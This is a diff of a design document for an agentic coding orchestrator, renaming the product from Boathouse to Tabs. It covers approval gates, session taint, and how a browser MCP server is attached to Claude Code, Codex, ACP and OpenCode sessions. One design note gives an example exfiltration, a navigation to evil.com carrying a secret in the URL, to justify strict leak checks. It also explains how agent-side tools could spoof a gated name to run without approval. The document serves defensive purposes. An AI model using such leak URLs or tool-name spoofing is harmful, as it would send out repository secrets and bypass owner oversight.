@@ -1,4 +1,4 @@
-# Coding orchestration for Boathouse
+# Coding orchestration for Tabs
 
 ## Handoff on 2026-12-21
 
@@ -10,9 +10,9 @@ Bot and coding composers share the same two rows. Add is on the left. Permission
 
 ## Original proposal
 
-Researched 2026-11-18. Owner ask: full agentic orchestration for coding, plus whether to use ACP. Scope addition: Boathouse becomes an agentic coding orchestrator with two ways in on the same sessions: a Bot driving sessions from chat, and the owner driving any of them from a Stage coding tab.
+Researched 2026-11-18. Owner ask: full agentic orchestration for coding, plus whether to use ACP. Scope addition: Tabs becomes an agentic coding orchestrator with two ways in on the same sessions: a Bot driving sessions from chat, and the owner driving any of them from a Stage coding tab.
 
-No product code in this PR. Boathouse state is read from `origin/build` at `d62383c44` plus `docs/acp-engine.md` on `spike/acp-engine` (#1036, draft).
+No product code in this PR. Tabs state is read from `origin/build` at `d62383c44` plus `docs/acp-engine.md` on `spike/acp-engine` (#1036, draft).
 
 ## 1. How each agent is reached
 
@@ -25,11 +25,11 @@ Each agent gets the best native channel; ACP is the fallback for the rest. `docs
 
 ## 2. Feature inventory
 
-Status: have / partial / missing, judged against `origin/build`. Size is for the proposed work (S under 1 day, M 1 to 3 days, L more). "Rules" notes how it fits Boathouse: chat-first, Bots drive by natural language, approvals through the gate as cards, plugin architecture, no pickers to start a session.
+Status: have / partial / missing, judged against `origin/build`. Size is for the proposed work (S under 1 day, M 1 to 3 days, L more). "Rules" notes how it fits Tabs: chat-first, Bots drive by natural language, approvals through the gate as cards, plugin architecture, no pickers to start a session.
 
 ### A. Connecting agents and models
 
-| # | Feature | Boathouse today | Status | Proposed work | Size | Fit |
+| # | Feature | Tabs today | Status | Proposed work | Size | Fit |
 |---|---|---|---|---|---|---|
 | 1 | Claude Code | SDK runner with `canUseToolFor` gate, optional live pty (`plugins/claude-code/runner.ts`, `perms.ts`, `interactive.ts`) | have | none | | native, gated |
 | 2 | Codex | app-server engine, `untrusted` pinned (`plugins/codex-cli/rpc.ts`, `perm.ts`; #1025) | have | none | | native, gated |
@@ -41,7 +41,7 @@ Status: have / partial / missing, judged against `origin/build`. Size is for the
 
 ### B. Sessions, projects, worktrees
 
-| # | Feature | Boathouse today | Status | Proposed work | Size | Fit |
+| # | Feature | Tabs today | Status | Proposed work | Size | Fit |
 |---|---|---|---|---|---|---|
 | 8 | Project and thread model | `Rec` per session scoped to `agentId`; repos in `CodeConfig.repos` (`plugins/claude-code/store.ts`, `repos.ts`) | partial | make the worktree the owner: sessions keyed by repo+worktree, visible to any Bot or tab (section 3) | M | the key redesign |
 | 9 | Git worktree per thread | worktree per session by default, base resolved and fetched (`claude-code/git.ts` `addWorktree`, `resolveBase`) | have | none | | allowlisted git only |
@@ -55,7 +55,7 @@ Status: have / partial / missing, judged against `origin/build`. Size is for the
 
 ### C. Git, review, landing
 
-| # | Feature | Boathouse today | Status | Proposed work | Size | Fit |
+| # | Feature | Tabs today | Status | Proposed work | Size | Fit |
 |---|---|---|---|---|---|---|
 | 17 | Commit, push, open PR | agent does it under a ship contract; `finish` sends the contract; push/PR gated (`ship.ts`, `gh.ts`, `claude-code/tools.ts`) | have | owner buttons in the tab call the same `finish` path | S (in P5) | gate stays; never merges by Bot |
 | 18 | PR status, checks, auto-settle on merge | `pollPrs`, phase `done` on merge (`finish.ts`) | have | none | | |
@@ -67,7 +67,7 @@ Status: have / partial / missing, judged against `origin/build`. Size is for the
 
 ### D. Control: approvals, plans, questions, steering
 
-| # | Feature | Boathouse today | Status | Proposed work | Size | Fit |
+| # | Feature | Tabs today | Status | Proposed work | Size | Fit |
 |---|---|---|---|---|---|---|
 | 24 | Permission modes | `ask` / `auto` / `allowed` (`CodePermissions`), plus the Bot's autonomy scale and Skip; per-command cards via `policy.ts` | have | map the three-step chip (`PERMISSION_STEPS`) onto a session in the tab | S | deterministic policy then model judge |
 | 25 | Per-command approvals as cards | cards in chat, same `approvalId`, restart-safe (`claude-code/prompts.ts`, `widgets.tsx`) | have | show the same pending ask in the tab (section 3) | S | |
@@ -80,7 +80,7 @@ Status: have / partial / missing, judged against `origin/build`. Size is for the
 
 ### E. Surfaces
 
-| # | Feature | Boathouse today | Status | Proposed work | Size | Fit |
+| # | Feature | Tabs today | Status | Proposed work | Size | Fit |
 |---|---|---|---|---|---|---|
 | 32 | Transcript view | read-only log tab (`plugins/claude-code/CodeLog.tsx`, tab kind `code`, `Viewer.tsx`) | partial | full transcript with tool rows, inline approvals, plan card | L | Stage tab kind via `registerTabKind` |
 | 33 | Composer for the owner | one-line steer input on the card (`widgets.tsx`) | partial | real composer in the tab | M | |
@@ -91,7 +91,7 @@ Status: have / partial / missing, judged against `origin/build`. Size is for the
 | 38 | Notifications | phone push for plan Bots and restarts (`runner.ts:340`), approval push | partial | push on any needs-you/done for owner-held sessions | S | Built (feat/code-notify-keys): `plugins/claude-code/codenotify.ts` coalesces one note per state change (SSE `codenote`); banner away, toast in the app, silent on that tab; phone push for what has none; Settings → Coding → Notifications (all / needs me / off) |
 | 39 | Keyboard shortcuts, palette | none for coding | missing | tab shortcuts: focus composer, approve/deny, switch session | S | Built (feat/code-notify-keys): `tab/keys.ts`, help popover; approve is ⌘↵ on the focused card only (⌘⇧A focuses it); not configurable |
 | 40 | Usage and cost | cost and tokens per session (`CodeSession.costUsd/tokens`) | partial | cost chip in tab header | S | |
-| 41 | Remote and phone | Boathouse daemon and iOS exist; coding session views on phone not checked | partial | out of scope here | | |
+| 41 | Remote and phone | Tabs daemon and iOS exist; coding session views on phone not checked | partial | out of scope here | | |
 | 42 | Outside agents via MCP | loopback `/mcp` with owner-made tokens | have | start, message, finish, stop and watch sessions from Claude Code / Codex / Cursor in a terminal | M | Built (feat/outside-agents-mcp): `plugins/claude-code/outside.ts`; Settings → Connections → Claude Code → Outside agents (token + snippet once, hashed, scopes per repo and action, activity, rename, revoke). Loopback peer, no Origin, Host checked. Untrusted participant `<name> (outside agent)`, never `source:'user'`: starts card the owner unless set to start without asking (attended-only engines refuse, ask-less engines always card), sessions run tainted, no approval/plan/question tools, worker text wrapped as untrusted, 30 calls/min per token. Co-input: its messages queue (never interrupt), and its stop/finish are refused while the owner used the session in the last 10 minutes (it has no card path). Revoke or a scope change withdraws its waiting start card and ends its waits; one start card at a time, 3 denials in an hour turn start off, past 3 live no-ask sessions a start asks. Bot and outside text reaches the worker under a sender line it cannot forge, never answers an open plan, and is sanitised for terminal sessions; tainted sessions' Bash always asks in the PreToolUse hook too |
 | 43 | Scheduled / webhook tasks | routines can start sessions (`origin: 'agent'`) | partial | none needed now | | |
 | 44 | Titles, branch names, commit text generated | title and branch from the brief (`intent.ts`) | have | none | | |
@@ -118,7 +118,7 @@ Today a session is a `Rec` with an `agentId` and a `parent` (the chat that start
 
 ## 4. The Stage coding tab
 
-Within Boathouse's Stage rules (tab kind registered once, split and full already exist):
+Within Tabs' Stage rules (tab kind registered once, split and full already exist):
 
 - **Header:** title, engine and model chips, branch and base, state chip (the existing `PHASE_VOCAB`), cost, and a "Shared with <Bots>" note with the owner's Hand to / Remove controls. Git toolbar: Commit, Push, Open PR as owner actions that go through the same ship contract and `finish` path (still carded where the gate says so; merge stays with the owner).
 - **Body:** transcript. Assistant text, collapsed tool rows (command, exit status, edited files), inline approval cards with Approve / Deny and "Always allow for this session" where `canAlways`, the question card, the plan card (accept / edit / reject), and a "needs you" banner. Hide-tool-calls toggle.
@@ -186,13 +186,13 @@ Non-goals (with reason): scratch no-project threads (Bots do quick file work dir
 
 ### Owner decision (2026-11-19): co-input replaces who-drives
 
-"Instead of me driving or Boathouse driving, let's just have both of us be able to input at once." Supersedes decision 1 above and the control model of #1043: no holder, no take or give, no takeover card. The owner and the Bots in `bots` can all send, queue and steer a session at any time. Owner-started sessions (the New tab) may start with no Bot, and the owner can hand one to a Bot from the tab; a Bot can ask to join with one approval card. A Bot's `stop` right after owner input needs a card. Details in section 3.
+"Instead of me driving or Tabs driving, let's just have both of us be able to input at once." Supersedes decision 1 above and the control model of #1043: no holder, no take or give, no takeover card. The owner and the Bots in `bots` can all send, queue and steer a session at any time. Owner-started sessions (the New tab) may start with no Bot, and the owner can hand one to a Bot from the tab; a Bot can ask to join with one approval card. A Bot's `stop` right after owner input needs a card. Details in section 3.
 
 ### Browser tools in Claude Code sessions (B4a, `feat/code-browser-tools`)
 
-A Claude Code session (Agent SDK and the interactive TUI) gets Boathouse's browser through one app-owned MCP server. `plugins/claude-code/browsermcp.ts` starts a loopback Streamable-HTTP host (the `claude-plan/mcphost.ts` one) per live session, with its own random bearer, and closes it when the session ends. Nothing is mounted on the main HTTP server (`/mcp` belongs to outside agents). The owner's own MCP config is still never loaded (`strictMcpConfig` / `--strict-mcp-config` stay).
+A Claude Code session (Agent SDK and the interactive TUI) gets Tabs' browser through one app-owned MCP server. `plugins/claude-code/browsermcp.ts` starts a loopback Streamable-HTTP host (the `claude-plan/mcphost.ts` one) per live session, with its own random bearer, and closes it when the session ends. Nothing is mounted on the main HTTP server (`/mcp` belongs to outside agents). The owner's own MCP config is still never loaded (`strictMcpConfig` / `--strict-mcp-config` stay).
 
-**The bearer never rides in argv.** SDK: the Agent SDK puts `--mcp-config <json>` on the claude process's argv, so the header is `Authorization: Bearer ${BOATHOUSE_MCP_TOKEN}` (Claude Code expands it) and the token goes in the process environment; checked live against the real CLI (the argv shows the reference, `ps -ww` never shows the token). TUI: `--mcp-config <0600 file in jobs/>` (the TUI's `env -i K=V` pairs are argv too, so no env route there), deleted when the session ends.
+**The bearer never rides in argv.** SDK: the Agent SDK puts `--mcp-config <json>` on the claude process's argv, so the header is `Authorization: Bearer ${TABS_MCP_TOKEN}` (Claude Code expands it) and the token goes in the process environment; checked live against the real CLI (the argv shows the reference, `ps -ww` never shows the token). TUI: `--mcp-config <0600 file in jobs/>` (the TUI's `env -i K=V` pairs are argv too, so no env route there), deleted when the session ends.
 
 **What a session can do.** One tool, `boathouse_browser`, with `navigate, read_page, find, get_text, click, type, key, scroll, screenshot, tabs_list, tab_new, tab_close, tab_switch` (the `ALLOWED` const; later PRs add `console`, `wait_for`, `preview_open` by name). It acts as the session's home Bot (`rec.agentId`, the Bot whose chat the cards land in), in that Bot's own browser partition, only while the Bot has the browser tool on and not blocked in Apps. Sessions started by an outside agent get no server. Tabs are per session: the session records only the tab id its own `tab_new`/`navigate` call returns; another session of the same Bot, the Bot's own chat tabs and the owner's tabs are refused by name, and `tabs_list` shows only the session's own. The Bot's active tab is never moved by a session call. At session end the last-used tab stays for the owner and the others close, except one the owner holds.
 
@@ -204,9 +204,9 @@ A Claude Code session (Agent SDK and the interactive TUI) gets Boathouse's brows
 
 **Where a coding session is stricter than a Bot (on purpose).** A coding worker has the repo's secrets in reach, and `navigate evil.com/?d=<secret>` is a send. So, in `browsermcp.ts` only (`strictCard`; Bots and `policy.ts` are untouched), these cards cannot be waived by Skip permissions, an allowed site, a standing grant or a task grant: (1) any `navigate` or `tab_new` whose URL trips the web gate's leak check (`webLeak` in `claude-code/policy.ts`, the check a tainted WebFetch gets), tainted or not; (2) once the session is tainted and the Bot's Skip is on, any action whose target page is not on this Mac (localhost, 127.0.0.0/8, [::1]); reads of a tab the session already has open keep their treatment. Floors (payment, send, takeover) apply as for a Bot. Untainted sessions, tainted sessions without Skip, and Bots behave as before.
 
-**Codex sessions have it too (B4b-Codex, `feat/code-browser-codex`).** The same host, tool and handler: `ensureBrowserMcp` also starts a host for a Codex session, and `codex-cli/query.ts` adds one MCP server named `boathouse` (built from the `mcpServers` and `env` options the runner already passes every engine, so the plugin imports nothing from `browsermcp.ts`) to the thread config of `thread/start`, `resume` and `fork` (`{ url, http_headers: { Authorization }, enabled: true }`, next to the `enabled: false` entries that switch the owner's servers off; read at each start, so a resumed thread gets the current host and bearer). Differences from Claude Code: the bearer travels in that config over the app-server's stdio JSON-RPC (Codex's `bearer_token_env_var` would need the token in the child's environment, which `codexEnv` scrubs by name), never argv or a file. Codex asks before an MCP call as a question (`mcp_tool_call_approval`); Boathouse answers only the one-time "Allow", and the gate call is named `mcp__boathouse__boathouse_browser`, so the same exact-name early allow in `prompts.ask` (own live host only) applies and the handler's card is the one decision. If the owner's own Codex config has a stdio server named `boathouse`, Codex cannot merge ours into it, so ours is dropped for that session (theirs stays disabled). Session taint reaches Codex's own command approvals as it does for any Codex session (the gate reads `rec.tainted`). Loopback MCP works under the network-off `boathouse` profile (verified live): the connection is made by the Codex process itself, not a sandboxed command.
+**Codex sessions have it too (B4b-Codex, `feat/code-browser-codex`).** The same host, tool and handler: `ensureBrowserMcp` also starts a host for a Codex session, and `codex-cli/query.ts` adds one MCP server named `boathouse` (built from the `mcpServers` and `env` options the runner already passes every engine, so the plugin imports nothing from `browsermcp.ts`) to the thread config of `thread/start`, `resume` and `fork` (`{ url, http_headers: { Authorization }, enabled: true }`, next to the `enabled: false` entries that switch the owner's servers off; read at each start, so a resumed thread gets the current host and bearer). Differences from Claude Code: the bearer travels in that config over the app-server's stdio JSON-RPC (Codex's `bearer_token_env_var` would need the token in the child's environment, which `codexEnv` scrubs by name), never argv or a file. Codex asks before an MCP call as a question (`mcp_tool_call_approval`); Tabs answers only the one-time "Allow", and the gate call is named `mcp__boathouse__boathouse_browser`, so the same exact-name early allow in `prompts.ask` (own live host only) applies and the handler's card is the one decision. If the owner's own Codex config has a stdio server named `boathouse`, Codex cannot merge ours into it, so ours is dropped for that session (theirs stays disabled). Session taint reaches Codex's own command approvals as it does for any Codex session (the gate reads `rec.tainted`). Loopback MCP works under the network-off `boathouse` profile (verified live): the connection is made by the Codex process itself, not a sandboxed command.
 
-**ACP "Other agents" have it too (`feat/code-browser-engines`).** `acp-engine/query.ts` hands the agent exactly one MCP server in `session/new`, `session/resume` and `session/load`, `{ type: 'http', name: 'boathouse', url, headers: [{ name: 'Authorization', value: 'Bearer <token>' }] }` (the ACP `McpServer` http form), only when the agent's `initialize` answer says `agentCapabilities.mcpCapabilities.http` is true; otherwise it passes none and the session runs without the browser. The bearer is expanded from the `options.env` variable the runner's header template names and travels in that JSON-RPC message over stdio: never argv, a file, or the agent's environment (`childEnv` drops it). An agent that rejects the entry gets the same call once more with `mcpServers: []`, so a session always starts. ACP puts no server name in a permission request or tool call, and the agent alone sets a call's title and kind, so Boathouse never gives an ACP call the early-allow gate name: any agent-side tool (an owner-configured server, repo-level agent settings, a title built from model-written text) could claim it and run with no Boathouse card. Our tool is gated like any other ACP tool, as `mcp__acp__boathouse_browser` (the normal ACP card; only `allow_once` is ever answered), and then the handler raises its own card, so an act in an ACP session shows two approvals; that is accepted for ACP. A call titled like ours that runs without asking stops the session as any unasked mutating call does. Session taint reaches the agent's own approvals through the gate as for any ACP session.
+**ACP "Other agents" have it too (`feat/code-browser-engines`).** `acp-engine/query.ts` hands the agent exactly one MCP server in `session/new`, `session/resume` and `session/load`, `{ type: 'http', name: 'boathouse', url, headers: [{ name: 'Authorization', value: 'Bearer <token>' }] }` (the ACP `McpServer` http form), only when the agent's `initialize` answer says `agentCapabilities.mcpCapabilities.http` is true; otherwise it passes none and the session runs without the browser. The bearer is expanded from the `options.env` variable the runner's header template names and travels in that JSON-RPC message over stdio: never argv, a file, or the agent's environment (`childEnv` drops it). An agent that rejects the entry gets the same call once more with `mcpServers: []`, so a session always starts. ACP puts no server name in a permission request or tool call, and the agent alone sets a call's title and kind, so Tabs never gives an ACP call the early-allow gate name: any agent-side tool (an owner-configured server, repo-level agent settings, a title built from model-written text) could claim it and run with no Tabs card. Our tool is gated like any other ACP tool, as `mcp__acp__boathouse_browser` (the normal ACP card; only `allow_once` is ever answered), and then the handler raises its own card, so an act in an ACP session shows two approvals; that is accepted for ACP. A call titled like ours that runs without asking stops the session as any unasked mutating call does. Session taint reaches the agent's own approvals through the gate as for any ACP session.
 
 **OpenCode sessions have it too.** `opencode/query.ts` adds the server to the running `opencode serve` with `PUT /api/experimental/mcp/boathouse` (`{ config: { type: 'remote', url, headers: { Authorization }, codemode: false, timeout: { execution } } }`), the call the Bot backend already makes in `opencode/client.ts`, with the bearer expanded from `options.env` and sent in that loopback request body only (never argv, never a config file; `serverEnv` scrubs it from the process environment). It waits for `/api/mcp` to report the server `connected` before the session is created, and is read at each start, so a resumed session gets the current host and bearer. It is not added (the session runs without the browser) when `/api/mcp` cannot be read, when the owner's OpenCode already has a server called `boathouse`, when the PUT fails, or when the server reports `failed`. OpenCode names an MCP tool `<server>_<tool>`, so `claudeName` already turns ours into `mcp__boathouse__boathouse_browser`, the name the early allow in `prompts.ask` matches; only the one-time `once` reply is ever sent. When ours was not added, a same-named tool is gated as `mcp__boathouse(owner)__...` (as Codex's `named()`), so it takes the normal card. The session rules stay `* ask`, so every MCP call asks; one that is made without asking still lands in the handler, which cards it. Page reads taint the session, so its next shell command asks as for any OpenCode session.
 
